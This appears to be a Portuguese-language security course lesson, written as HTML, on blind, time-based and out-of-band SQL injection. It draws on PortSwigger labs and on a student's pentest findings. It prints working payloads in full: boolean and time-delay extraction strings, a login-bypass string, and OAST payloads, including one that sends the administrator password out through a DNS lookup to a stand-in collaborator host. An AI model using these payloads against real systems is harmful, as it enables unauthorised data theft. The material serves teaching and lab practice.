@@ -1,0 +1,356 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>SQL Injection — Parte 2: Blind, Time-Based e OAST</title>
+<script src="https://cdn.tailwindcss.com"></script>
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/katex@0.16.11/dist/katex.min.css">
+<script defer src="https://cdn.jsdelivr.net/npm/katex@0.16.11/dist/katex.min.js"></script>
+<script defer src="https://cdn.jsdelivr.net/npm/katex@0.16.11/dist/contrib/auto-render.min.js" onload="renderMathInElement(document.body, {delimiters: [{left: '$$', right: '$$', display: true}, {left: '$', right: '$', display: false}]});"></script>
+<style>
+/* Segurança da Informação — shared lesson stylesheet, Tufte-inspired */
+:root {
+  --ink: #1a1a1a;
+  --paper: #fdfbf7;
+  --rule: #d8d2c4;
+  --accent: #8a1f11;
+  --code-bg: #f4f1e8;
+  --muted: #6b6559;
+  --ok: #2f6f4e;
+  --bad: #b8341f;
+  --sans: -apple-system, "Segoe UI", Helvetica, Arial, sans-serif;
+  --serif: "Iowan Old Style", "Palatino Linotype", Palatino, Georgia, serif;
+  --mono: "SF Mono", Menlo, Consolas, monospace;
+}
+* { box-sizing: border-box; }
+body {
+  background: var(--paper);
+  color: var(--ink);
+  font-family: var(--serif);
+  font-size: 19px;
+  line-height: 1.55;
+  padding: 3rem 0 6rem;
+}
+h1, h2, h3 { font-family: var(--sans); font-weight: 700; line-height: 1.2; }
+h1 { font-size: 2.1rem; border-bottom: 3px solid var(--ink); padding-bottom: .4rem; margin-bottom: .3rem; }
+.kicker { font-family: var(--sans); text-transform: uppercase; letter-spacing: .08em; font-size: .78rem; color: var(--muted); margin-bottom: .4rem; }
+h2 { font-size: 1.4rem; margin-top: 2.4rem; border-bottom: 1px solid var(--rule); padding-bottom: .2rem; }
+h3 { font-size: 1.1rem; margin-top: 1.6rem; color: var(--accent); }
+p, li { max-width: 68ch; }
+p, ul, ol, blockquote, pre { margin: 0 0 1.15em; }
+ul, ol { padding-left: 1.4em; }
+ul { list-style: disc; }
+ol { list-style: decimal; }
+li { margin-bottom: .3em; }
+li > ul, li > ol { margin-top: .3em; margin-bottom: 0; }
+a { color: var(--accent); }
+code, pre { font-family: var(--mono); font-size: .88em; }
+code { background: var(--code-bg); padding: .1em .35em; border-radius: 3px; }
+pre { background: var(--code-bg); padding: 1rem; overflow-x: auto; border-left: 3px solid var(--accent); border-radius: 3px; }
+pre code { background: none; padding: 0; }
+blockquote { border-left: 3px solid var(--rule); margin-left: 0; padding-left: 1rem; color: var(--muted); font-style: italic; }
+.sidenote, .marginnote {
+  font-size: .9rem; line-height: 1.5; color: var(--muted); font-family: var(--sans);
+  border-left: 3px solid var(--accent); background: var(--code-bg);
+  padding: .7rem 1rem; border-radius: 4px; margin: 1rem 0;
+}
+table { border-collapse: collapse; width: 100%; margin: 1.2rem 0; font-size: .92rem; }
+th, td { border: 1px solid var(--rule); padding: .5rem .7rem; text-align: left; vertical-align: top; }
+th { background: var(--code-bg); font-family: var(--sans); }
+.callout {
+  border: 1px solid var(--rule); border-left: 4px solid var(--accent);
+  background: var(--code-bg); padding: .9rem 1.1rem; border-radius: 4px; margin: 1.4rem 0;
+}
+.callout.warn { border-left-color: #b8860b; }
+.callout.win { border-left-color: #2f6f4e; }
+.source { font-family: var(--sans); font-size: .8rem; color: var(--muted); }
+.nav {
+  font-family: var(--sans); font-size: .85rem; display: flex; justify-content: space-between;
+  border-top: 1px solid var(--rule); margin-top: 3rem; padding-top: 1rem; color: var(--muted);
+}
+.nav a { text-decoration: none; }
+.ask-teacher {
+  font-family: var(--sans); font-size: .85rem; color: var(--muted);
+  border: 1px dashed var(--rule); padding: .7rem 1rem; border-radius: 4px; margin-top: 2rem;
+}
+.quiz { border: 1px solid var(--rule); border-radius: 6px; padding: 1rem 1.2rem; margin: 1.4rem 0; background: #fff; }
+.quiz summary { font-family: var(--sans); cursor: pointer; font-weight: 600; }
+.quiz .answer { margin-top: .6rem; padding-top: .6rem; border-top: 1px dashed var(--rule); }
+
+
+/* --- exam-prep components (adotado do workspace de Machine Learning) --- */
+.toc { background: #f6f4ee; border: 1px solid var(--rule); border-radius: 6px; padding: 1rem 1.4rem; margin: 1.5rem 0; }
+.toc h3 { margin-top: 0; font-size: .8rem; text-transform: uppercase; letter-spacing: .04em; color: var(--muted); font-family: var(--sans); }
+.toc ol { margin: 0; padding-left: 1.2rem; }
+.toc li { margin-bottom: .2rem; }
+.steps { counter-reset: step; list-style: none; padding-left: 0; }
+.steps li { counter-increment: step; margin-bottom: .6rem; padding-left: 2.2rem; position: relative; }
+.steps li::before {
+  content: counter(step);
+  position: absolute; left: 0; top: 0;
+  width: 1.6rem; height: 1.6rem; border-radius: 50%;
+  background: var(--accent); color: #fff;
+  font-size: .8rem; font-weight: 700; font-family: var(--sans);
+  display: flex; align-items: center; justify-content: center;
+}
+.pegadinha { border-left: 3px solid var(--bad); padding-left: .8rem; margin: .8rem 0; font-size: .92rem; }
+.reconhecer { background: #eef6ee; border-left: 3px solid var(--ok); padding: .6rem .9rem; margin: .8rem 0; font-size: .92rem; border-radius: 4px; }
+.circulo { display: inline-block; border: 2px solid var(--accent); border-radius: 50%; padding: .05em .55em; font-weight: 700; line-height: 1.6; }
+.calc-problem { border: 1px solid var(--rule); border-radius: 6px; padding: 1rem 1.2rem; margin: 1.4rem 0; background: #fff; }
+.calc-problem .prompt { font-family: var(--sans); font-weight: 700; font-size: .88rem; color: var(--muted); margin-bottom: .6rem; }
+.calc-problem .origem { font-size: .85rem; color: var(--muted); font-style: italic; margin-bottom: .6rem; }
+.calc-problem .model-answer { font-size: .95rem; }
+</style>
+</head>
+<body>
+<nav id="teach-sidebar" class="fixed inset-y-0 left-0 z-50 hidden w-72 overflow-y-auto bg-neutral-900 px-3 py-4 lg:block">
+<div class="mb-4 px-2">
+<div class="text-[11px] font-semibold uppercase tracking-wider text-neutral-500">Segurança da Informação</div>
+<a href="../MISSION.md" class="text-[11px] text-neutral-500 hover:text-neutral-300">Mission / Resources &rarr;</a>
+</div>
+<div class="mb-1 px-2 text-[11px] font-semibold uppercase tracking-wider text-amber-500">AV1 — Aplicações Web</div>
+<a href="0001-motivacao-panorama-seguranca-cibernetica.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">01. Motivação e panorama</a>
+
+<a href="0002-protocolo-http.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">02. Protocolo HTTP</a>
+
+<a href="0003-criptografia-simetrica.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">03. Criptografia simétrica</a>
+
+<a href="0004-criptografia-assimetrica.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">04. Criptografia assimétrica</a>
+
+<a href="0005-simetrica-vs-assimetrica-hibrido.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">05. Simétrica vs. assimétrica</a>
+
+<a href="0006-tls-handshake-certificados.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">06. TLS: handshake e certificados</a>
+
+<a href="0007-hsts-e-hardening-https.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">07. HSTS e hardening HTTPS</a>
+
+<a href="0008-falhas-gerenciamento-sessao.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">08. Falhas de gerenciamento de sessão</a>
+
+<a href="0009-falhas-mecanismo-autenticacao.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">09. Falhas de autenticação</a>
+
+<a href="0010-falhas-controle-acesso.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">10. Falhas de controle de acesso</a>
+
+<a href="0011-xss-parte-1-refletido-persistido.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">11. XSS — Parte 1</a>
+
+<a href="0012-xss-parte-2-dom-based.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">12. XSS — Parte 2 (DOM)</a>
+
+<a href="0013-csrf-e-cors.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">13. CSRF e CORS</a>
+
+<a href="0014-sql-injection-parte-1-union-error.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">14. SQLi — Parte 1</a>
+
+<a href="0015-sql-injection-parte-2-blind.html" data-current='1' class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">15. SQLi — Parte 2 (Blind)</a>
+
+<a href="0016-injecao-xml-xxe.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">16. Injeção de XML (XXE)</a>
+
+<div class="mb-1 mt-4 px-2 text-[11px] font-semibold uppercase tracking-wider text-neutral-500">AV2 — em breve</div>
+<p class="px-2 text-[12px] text-neutral-600 italic">Corrupção de memória fica para depois.</p>
+<div class="mb-1 mt-4 px-2 text-[11px] font-semibold uppercase tracking-wider text-sky-500">Simulados (V/F)</div>
+<a href="../simulados/simulado-2026-1.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">2026.1 (gabarito real)</a>
+
+<a href="../simulados/simulado-2025-2.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">2025.2 (gabarito oficial)</a>
+
+<a href="../simulados/simulado-2025-1.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">2025.1</a>
+
+<div class="mb-1 mt-4 px-2 text-[11px] font-semibold uppercase tracking-wider text-emerald-500">Referência rápida</div>
+<a href="../reference/http-taxonomia-vulnerabilidades-cheatsheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">HTTP: taxonomia de vulnerabilidades</a>
+
+<a href="../reference/tls-https-hsts-cheatsheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">TLS / HTTPS / HSTS</a>
+
+<a href="../reference/sessao-autenticacao-controle-acesso-cheatsheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">Sessão / Auth / Controle de acesso</a>
+
+<a href="../reference/xss-cheat-sheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">XSS</a>
+
+<a href="../reference/csrf-cors-cheatsheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">CSRF / CORS</a>
+
+<a href="../reference/sql-injection-cheatsheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">SQL Injection</a>
+
+<a href="../reference/xxe-cheatsheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">XXE</a>
+
+</nav>
+<button id="teach-sidebar-toggle" class="fixed left-3 top-3 z-50 rounded bg-neutral-900 px-3 py-2 text-xs text-white lg:hidden">&#9776; Lições</button>
+<script>
+(function(){
+  var sb = document.getElementById('teach-sidebar');
+  var btn = document.getElementById('teach-sidebar-toggle');
+  btn.addEventListener('click', function(){ sb.classList.toggle('hidden'); });
+  var here = location.pathname.split('/').pop();
+  document.querySelectorAll('#teach-sidebar a.sidebar-link').forEach(function(a){
+    var target = a.getAttribute('href').split('/').pop();
+    if (target === here) { a.classList.add('bg-neutral-700','text-white','font-semibold'); }
+  });
+})();
+</script>
+<div class="lg:pl-72"><div class="mx-auto max-w-[1100px] px-4 sm:px-8 lg:px-12">
+
+
+<div class="kicker">AV1 · Aula 07 · SQL Injection · Parte 2 de 2</div>
+<h1>SQL Injection — Blind, Time-Based e OAST</h1>
+
+<p>Você já resolveu os labs 6 e 7 do PortSwigger (conditional responses via cookie <code>TrackingId</code>, e time delays com <code>pg_sleep</code> no PostgreSQL), e escreveu scripts Python próprios com busca binária para o tamanho da senha e <code>ThreadPoolExecutor</code> para paralelizar a extração caractere a caractere. Esta lição não reensina esse fluxo — ela formaliza o modelo teórico por trás dele, cobre a técnica que falta na sua experiência prática (OAST), analisa os pontos frágeis dos seus próprios scripts, e conecta tudo aos achados V-03/V-04 do seu pentest.</p>
+
+<div class="toc">
+<h3>Nesta lição</h3>
+<ol>
+<li><a href="#sinal-vs-dado">Por que "blind" muda o jogo: sinal vs. dado</a></li>
+<li><a href="#boolean-based">Boolean-based: respostas condicionais e erros condicionais</a></li>
+<li><a href="#time-based">Time-based: quando não sobra sinal nenhum</a></li>
+<li><a href="#oast">Out-of-band (OAST): quando nem o tempo vaza</a></li>
+<li><a href="#pentest-real">Conectando com o pentest real: V-03 e V-04</a></li>
+</ol>
+</div>
+
+<h2 id="sinal-vs-dado">Por que "blind" muda o jogo: sinal vs. dado</h2>
+
+<p>Vale lembrar a moldura da Parte 1: SQL injection é uma instância da família "injeções no servidor" da taxonomia do professor (junto de XPath, LDAP, comandos de SO, XML/XXE etc. — <a href="0014-sql-injection-parte-1-union-error.html#taxonomia">ver taxonomia completa</a>). Blind SQLi não muda essa causa raiz — o parser do SGBD continua confundindo dado com sintaxe. O que muda é só o canal de sinal disponível para o atacante observar o efeito.</p>
+
+<p>Na Parte 1, a exploração dependia de a aplicação <em>refletir</em> o resultado da query — uma linha extra do <code>UNION</code>, um texto de erro. Em SQL injection blind, a resposta HTTP é idêntica (ou quase) independente do resultado da query. Não existe canal direto de leitura. O que existe é, na melhor das hipóteses, <strong>um único bit de sinal por requisição</strong>: a condição que você injetou foi verdadeira ou falsa.</p>
+
+<div class="reconhecer">
+<strong>Como reconhecer que é blind:</strong> você já confirmou o ponto de injeção (payload de detecção deu alguma reação), mas a resposta HTTP não muda de conteúdo entre uma condição verdadeira e uma falsa, e nenhuma mensagem de erro do SGBD aparece na tela. Se sobrar qualquer diferença de conteúdo (mesmo sutil — um contador, uma ordem de itens) ou qualquer erro refletido, comece pela Parte 1 (UNION/error-based); só é blind se o único sinal restante for booleano (true/false na página) ou temporal (delay perceptível).
+</div>
+
+<div class="pegadinha">
+<strong>Pegadinha comum:</strong> concluir que, porque a aplicação não reflete nada na tela, o parâmetro "não é vulnerável" ou é de baixa severidade. Blind SQLi é tão explorável quanto UNION-based — só exige mais requisições. Na banca, "não há saída visível" não é evidência de ausência de vulnerabilidade; é evidência de que você precisa mudar de canal (booleano, tempo ou OAST), não de que a aplicação está segura.
+</div>
+
+<p>Isso reduz blind SQLi a um problema de busca em um oráculo binário: para extrair uma string de comprimento <em>n</em>, sobre um alfabeto de tamanho <em>k</em>, a abordagem ingênua (testar cada caractere do alfabeto com <code>=</code>) custa até <em>k</em> requisições por posição; comparar o valor ordinal do caractere com <code>&gt;</code>/<code>&lt;</code> via busca binária custa <code>⌈log₂ k⌉</code> requisições por posição. É exatamente a lógica que você já implementou para o <em>tamanho</em> da senha (busca binária sobre <code>LENGTH(password) &gt; mid</code>) — o ponto cego dos seus dois scripts (Code Samples 6 e 7) é que, para o <em>conteúdo</em> de cada caractere, ambos voltam a uma varredura linear sobre o alfabeto (compensada com paralelismo via threads), em vez de aplicar a mesma busca binária sobre o valor ASCII do caractere:</p>
+
+<pre><code>-- Linear (seu script): até 62 requisições por posição, paralelizadas
+SUBSTRING(password,{pos},1) = '{letter}'  -- para cada letter em [a-zA-Z0-9]
+
+-- Binária sobre ASCII: ~7 requisições por posição, sequenciais
+SUBSTRING(password,{pos},1) &gt; CHAR({mid})</code></pre>
+
+<p>Paralelizar 62 tentativas com <code>ThreadPoolExecutor</code> é uma solução de engenharia válida (e foi o que você fez), mas vale registrar o trade-off: busca binária ASCII generaliza sem custo extra para alfabetos muito maiores (dados binários, UUIDs com símbolos, hashes hex) onde paralelizar centenas de valores por thread deixa de compensar, e reduz a carga total gerada contra o alvo — relevante quando rate limiting é uma das defesas em jogo.</p>
+
+<h2 id="boolean-based">Boolean-based: respostas condicionais e erros condicionais</h2>
+
+<p>O que você já fez no lab 6 é a forma canônica: injetar <code>AND &lt;condição&gt;</code> e observar se um sinal de comportamento observável (nesse caso, a string <code>"Welcome back!"</code> na resposta) aparece ou some. O oráculo pode ser qualquer coisa que a aplicação deixe vazar de forma consistente: presença de um texto, tamanho da resposta, código de status HTTP, um header específico, até o destino de um redirect.</p>
+
+<div class="calc-problem">
+<div class="prompt">Lab PortSwigger resolvido — "Blind SQL injection with conditional responses" (lab 6)</div>
+<div class="origem">De onde vêm os valores: o cookie <code>TrackingId</code> é o ponto de injeção (não um campo de formulário visível); o nome de usuário-alvo (<code>administrator</code>) é dado pelo enunciado do lab. O oráculo (string <code>"Welcome back!"</code> presente ou ausente na resposta) foi identificado observando a diferença entre uma condição forçadamente verdadeira e uma forçadamente falsa no mesmo cookie.</div>
+<div class="model-answer">
+Payload no cookie: <code>TrackingId=xyz' AND SUBSTRING((SELECT password FROM users WHERE username='administrator'),{pos},1)='{letter}'--</code><br>
+Script Python: busca binária sobre o comprimento (<code>LENGTH(password) &gt; mid</code>), depois varredura linear paralelizada com <code>ThreadPoolExecutor</code> sobre o alfabeto <code>[a-zA-Z0-9]</code> para cada posição.
+</div>
+</div>
+
+<ol class="steps">
+<li>Confirme o oráculo: injete uma condição obviamente verdadeira (<code>AND 1=1</code>) e uma obviamente falsa (<code>AND 1=2</code>) no mesmo parâmetro; identifique qual sinal observável muda entre as duas (texto, tamanho de resposta, status HTTP, erro).</li>
+<li>Determine o comprimento do dado-alvo por busca binária: injete <code>LENGTH(password) &gt; mid</code>, ajustando <code>mid</code> pela metade do intervalo restante a cada resposta, até fechar o valor exato.</li>
+<li>Para cada posição de caractere, aplique busca binária sobre o valor ASCII: <code>SUBSTRING(password,pos,1) &gt; CHAR(mid)</code>, reduzindo o intervalo <code>[32,126]</code> a cada resposta (~7 requisições por posição, em vez de até 62 testando igualdade linear).</li>
+<li>Repita para todas as posições até reconstruir a string completa.</li>
+</ol>
+
+<p>Uma variante que <strong>não</strong> depende de a aplicação já diferenciar resultados: <strong>conditional errors</strong>. Quando a aplicação sempre responde igual independente do resultado da query, mas ainda deixa vazar <em>se ocorreu um erro no SGBD</em> (um HTTP 500 genérico, por exemplo), você pode forçar o erro condicionalmente:</p>
+
+<pre><code>xyz<span class="circulo">'</span> AND (SELECT CASE WHEN (1=1) THEN 1/0 ELSE 'a' END)='a</code></pre>
+
+<p>Se a condição é verdadeira, o <code>CASE</code> retorna <code>1/0</code> (erro de divisão por zero); se falsa, retorna <code>'a'</code> (sem erro). O sinal aqui não é o conteúdo da resposta — é a <em>existência</em> de uma falha. Isso é útil precisamente quando a aplicação já tratou o caso do lab 6 (removeu qualquer diferença visível de conteúdo) mas ainda não trata exceções do driver de banco de forma uniforme.</p>
+
+<h2 id="time-based">Time-based: quando não sobra sinal nenhum</h2>
+
+<p>Se a aplicação nem diferencia conteúdo, nem vaza erro, o único canal que resta é o tempo de resposta — porque a query roda de forma síncrona no processamento da requisição. Você já explorou isso no lab 7 usando <code>pg_sleep</code> do PostgreSQL dentro de um <code>CASE WHEN</code>. A função de delay muda por SGBD:</p>
+
+<div class="calc-problem">
+<div class="prompt">Lab PortSwigger resolvido — "Blind SQL injection with time delays" (lab 7)</div>
+<div class="origem">De onde vêm os valores: mesmo ponto de injeção do lab anterior (cookie <code>TrackingId</code>), mas sem nenhuma diferença de conteúdo entre condição verdadeira/falsa — só resta o tempo de resposta como canal. O SGBD por trás do lab é PostgreSQL (identificável pela disponibilidade de <code>pg_sleep</code>, testada por tentativa).</div>
+<div class="model-answer">
+Payload: <code>TrackingId=xyz'||(SELECT CASE WHEN (condição) THEN pg_sleep(5) ELSE pg_sleep(0) END)--</code><br>
+Script Python: mesma estrutura do lab 6, trocando o oráculo de "string presente/ausente" para "tempo de resposta &gt; threshold com margem", com confirmação dupla por posição e <code>ThreadPoolExecutor(max_workers=5)</code> para paralelizar.
+</div>
+</div>
+
+<ol class="steps">
+<li>Confirme a capacidade de gerar delay: injete um <code>SLEEP</code>/<code>pg_sleep</code>/<code>WAITFOR DELAY</code> incondicional (sem <code>CASE WHEN</code>) e meça se a resposta demora o tempo esperado — isola "o delay funciona" de "a condição está correta".</li>
+<li>Envolva o delay em <code>CASE WHEN &lt;condição&gt; THEN sleep ELSE sleep(0) END</code> (ou equivalente) para transformar o delay num oráculo condicional.</li>
+<li>Defina um threshold com margem (ex.: <code>threshold - 0.15s</code>) acima da latência normal observada sem payload, para absorver jitter de rede.</li>
+<li>Exija uma segunda confirmação por posição antes de aceitar um "verdadeiro", para reduzir falso positivo por congestionamento pontual.</li>
+<li>Combine com busca binária sobre o valor ASCII (mesmo princípio do boolean-based) para não precisar de uma requisição por caractere do alfabeto.</li>
+</ol>
+
+<table>
+<tr><th>SGBD</th><th>Mecanismo de delay</th></tr>
+<tr><td>MySQL</td><td><code>SLEEP(n)</code>, ou <code>BENCHMARK(count, expr)</code> quando <code>SLEEP</code> está bloqueado</td></tr>
+<tr><td>PostgreSQL</td><td><code>pg_sleep(n)</code> — o que você já usou</td></tr>
+<tr><td>MSSQL</td><td><code>WAITFOR DELAY '0:0:n'</code>, geralmente após empilhar com <code>;</code></td></tr>
+<tr><td>Oracle</td><td>Sem <code>SLEEP</code> nativo acessível por padrão; usa-se <code>DBMS_LOCK.SLEEP(n)</code> (requer privilégio) ou uma junção cartesiana pesada como delay "artesanal"</td></tr>
+</table>
+
+<h3>Pontos frágeis do seu próprio script — vale revisar</h3>
+
+<div class="callout warn">
+<strong>1. Threshold e ruído de rede.</strong> Seu script já mitiga isso corretamente (<code>threshold - 0.15</code> de margem, e uma segunda confirmação por posição antes de aceitar um "sim"). Isso é o padrão certo: latência de rede varia, e um único request lento por congestionamento pode gerar um falso positivo. A causa raiz teórica: o tempo de resposta mistura o delay injetado com jitter de rede e fila do servidor — sem uma margem e sem confirmação, sua taxa de falso positivo sobe com o número de requisições feitas.</div>
+
+<div class="callout warn">
+<strong>2. Concorrência pode corromper o próprio oráculo.</strong> Seu script de time-based usa <code>ThreadPoolExecutor(max_workers=5)</code> disparando até 5 payloads de <code>pg_sleep</code> simultâneos contra o mesmo alvo. Se o SGBD ou o pool de conexões da aplicação serializar essas conexões (ou se houver um limite de conexões concorrentes), os delays se empilham — uma requisição que deveria demorar 4s pode demorar 12s porque está na fila atrás de outras duas que também dormem. Isso não é um bug do seu código; é uma limitação do modelo de time-based sob paralelismo. Vale testar: reduzir workers e observar se a variância dos tempos medidos cai. Boolean-based e error-based não têm esse problema porque não competem por um recurso de tempo compartilhado.</div>
+
+<h2 id="oast">Out-of-band (OAST): quando nem o tempo vaza</h2>
+
+<p>Existe um cenário mais adversarial que os dois anteriores: a aplicação dispara a query em uma thread separada e responde ao cliente <em>antes</em> de o SGBD terminar de processá-la (processamento assíncrono, fire-and-forget). Nesse caso, conteúdo, erro e tempo de resposta HTTP são todos independentes do resultado da query — não sobra sinal síncrono nenhum para observar.</p>
+
+<p>A saída é sair do canal HTTP inteiramente. OAST (Out-of-band Application Security Testing) força o SGBD a fazer uma <strong>conexão de rede de saída</strong> — tipicamente uma resolução DNS — para um servidor que você controla, embutindo o dado extraído no próprio nome do subdomínio consultado.</p>
+
+<h3>Por que DNS especificamente</h3>
+
+<p>DNS é o canal preferido por três motivos práticos: (1) egress de DNS é liberado por padrão na esmagadora maioria das redes corporativas, porque é essencial para operação normal de qualquer sistema; (2) é connectionless do ponto de vista do SGBD — ele não precisa manter uma conexão TCP aberta de volta para você, só emitir uma consulta; (3) ferramentas como Burp Collaborator (ou o equivalente open-source, interactsh) geram um subdomínio único por teste e expõem um servidor de polling, então você recebe confirmação de que a interação ocorreu sem precisar operar sua própria infraestrutura de DNS.</p>
+
+<h3>Payloads por SGBD</h3>
+
+<table>
+<tr><th>SGBD</th><th>Mecanismo</th></tr>
+<tr><td>MSSQL</td><td><code>exec master..xp_dirtree '//SUBDOMAIN.collab.net/a'</code> — força lookup DNS + tentativa SMB</td></tr>
+<tr><td>Oracle</td><td><code>extractvalue(xmltype('&lt;!DOCTYPE r [ &lt;!ENTITY % e SYSTEM "http://SUBDOMAIN.collab.net/"&gt; %e;]&gt;'),'/l')</code> — abusa do parser XML interno para buscar uma entidade externa</td></tr>
+<tr><td>MySQL (Windows)</td><td><code>LOAD_FILE('\\\\SUBDOMAIN.collab.net\\a')</code> — via API <code>CreateFile</code> do Windows, só funciona com o SGBD rodando em Windows e sem restrições de <code>secure_file_priv</code></td></tr>
+</table>
+
+<div class="callout">
+<strong>Ponto notável:</strong> o payload Oracle acima é, na prática, um XXE (XML External Entity) disparado <em>de dentro</em> de uma injeção SQL — o SGBD Oracle expõe funções (<code>extractvalue</code>, <code>xmltype</code>) que fazem parsing de XML como efeito colateral de operações aparentemente não relacionadas a arquivos ou rede. É o mesmo padrão da técnica error-based com <code>extractvalue</code> da Parte 1 (função com propósito legítimo, mal utilizada como canal de erro), agora usada para rede em vez de para erro — e é uma ponte direta para a Aula 14 (Injeção de XML/XXE), que trata desse mesmo parser como vulnerabilidade primária, não só como efeito colateral de SQLi.
+</div>
+
+<h3>A vantagem real do OAST: exfiltração em uma requisição</h3>
+
+<p>Boolean-based e time-based extraem <strong>um bit por requisição</strong>. OAST pode exfiltrar uma string inteira em uma única interação, porque o dado vira parte do nome de domínio consultado, não um sinal binário:</p>
+
+<pre><code>'; declare @p varchar(1024);
+set @p=(SELECT password FROM users WHERE username='administrator');
+exec('master..xp_dirtree "//'+@p+'.SUBDOMAIN.collab.net/a"')--</code></pre>
+
+<p>A senha aparece literalmente como label do subdomínio no log de DNS do Collaborator: <code>S3cure.SUBDOMAIN.collab.net</code>. Isso substitui dezenas ou centenas de requisições de busca binária por uma única interação de rede — motivo pelo qual o PortSwigger recomenda OAST mesmo em cenários onde boolean/time-based também funcionariam.</p>
+
+<div class="callout warn">
+OAST não é bala de prata. Falha quando: egress de DNS é filtrado para resolvedores não aprovados; o usuário do banco não tem privilégio para a função/extensão explorada; o SGBD está sandboxado (RDS, por exemplo, desabilita <code>xp_cmdshell</code>/<code>xp_dirtree</code> por padrão); labels DNS têm limite de 63 caracteres por segmento e 253 no total, exigindo encoding (base32/hex) e fragmentação para payloads maiores. Nesses casos, volta-se para boolean ou time-based como fallback.
+</div>
+
+<h2 id="pentest-real">Conectando com o pentest real: V-03 e V-04</h2>
+
+<p>Vale notar algo sobre os dois achados do seu pentest (<code>V-03 — SQL Injection em Autenticação</code> e <code>V-04 — SQL Injection em Busca de Cursos</code>): nenhum dos dois foi blind. V-03 deu sinal direto via sucesso/falha de login; V-04 devolveu os dados extraídos diretamente na listagem via <code>UNION SELECT</code>. É por isso que os dois foram fáceis de provar e documentar como <strong>Crítica</strong> — a aplicação fez o trabalho de vazar o dado por você.</p>
+
+<div class="calc-problem">
+<div class="prompt">Achado real de pentest — V-03: SQL Injection em Autenticação</div>
+<div class="origem">De onde vem o payload: os campos <code>username</code>/<code>password</code> do formulário de login em <code>app/routes/auth.py</code> são concatenados diretamente na query de autenticação (CWE-89). O oráculo não é blind neste achado — sucesso de login vs. "credenciais inválidas" já é sinal booleano direto e visível, por isso a exploração não precisou de busca binária nem de tempo.</div>
+<div class="model-answer">
+Payload: <code>' OR '1'='1'--</code> (ou variante dirigida a um usuário específico, <code>admin'--</code>) no campo <code>username</code>.<br>
+Por que isso não muda mesmo que a mensagem de erro seja suprimida (ver quiz abaixo): o próprio par sucesso/falha de login continua sendo um oráculo booleano suficiente.
+</div>
+</div>
+
+<details class="quiz">
+<summary>Se a aplicação do achado V-03 for corrigida apenas para parar de mostrar mensagens de erro SQL e sempre retornar "credenciais inválidas" de forma genérica, o login continua vulnerável?</summary>
+<div class="answer">Sim. A causa raiz registrada no relatório é a concatenação de string na query (CWE-89) em <code>app/routes/auth.py</code> — suprimir a mensagem de erro remove só o <em>sinal de erro visível</em>, não o ponto de injeção. O próprio resultado de login (sucesso vs. "credenciais inválidas") já é um oráculo booleano suficiente para boolean-based; e mesmo que esse sinal também fosse neutralizado (sempre a mesma resposta, mesmo tempo), time-based ou OAST continuariam funcionando, porque atacam a mesma concatenação insegura por um canal diferente. "Esconder o vazamento" empurra o atacante da Parte 1 desta lição para a Parte 2 — não fecha a vulnerabilidade.</div>
+</details>
+
